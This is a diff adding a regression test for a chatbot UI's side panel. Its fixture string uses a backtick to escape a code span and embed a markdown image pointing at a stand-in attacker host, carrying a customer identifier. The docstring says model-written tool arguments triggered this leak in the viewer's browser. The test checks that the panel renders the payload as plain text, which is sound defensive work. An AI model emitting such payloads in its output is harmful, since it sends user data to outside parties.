@@ -133,3 +133,18 @@ def test_rule_alert_row_shows_severity_and_runbook() -> None:
         ]  # fmt: skip
     )
     assert rows[0].title == "alerta AL-CANARY (critical)" and "#al-canary" in rows[0].detail
+
+
+def test_tool_args_cannot_break_out_of_the_side_panel() -> None:
+    """Review M-14: a backtick in model-written args closed the code span and the image
+    after it rendered, so the viewer's browser fetched it."""
+    from markdown_it import MarkdownIt
+
+    from shopbot.ui.view import panel_line
+
+    payload = "x` ![a](https://attacker.example/p?d=C002-Bruno) `"
+    events = [{"event": "tool_call", "tool": "search_faq", "args": {"query": payload}}]
+    line = panel_line(describe_events(events)[0])
+    tokens = [t for b in MarkdownIt("commonmark").parse(line) for t in (b.children or [])]
+    assert not [t for t in tokens if t.type in ("image", "link_open", "html_inline")]
+    assert "attacker" in "".join(t.content for t in tokens)  # still shown, as text
